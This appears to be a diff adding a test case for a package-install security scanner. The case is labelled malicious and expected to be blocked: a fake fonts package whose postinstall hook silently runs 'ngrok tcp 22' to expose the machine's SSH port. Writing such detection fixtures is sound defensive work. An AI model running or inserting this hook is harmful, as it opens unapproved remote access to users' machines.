@@ -1,0 +1,18 @@
+{
+  "id": "postinstall-opens-tunnel",
+  "title": "Install script that opens a tunnel to this computer",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The install script starts a tunnel program, so whoever has the address reaches the SSH port of this computer.",
+  "trigger": "npm install",
+  "incident": "Tunnels as a way in (Protocol Tunneling)",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1572/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-fonts\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fonts\",\n  \"scripts\": {\n    \"postinstall\": \"ngrok tcp 22 >/dev/null 2>&1 &\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "index.js": "module.exports = 'PAH-CANARY';\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
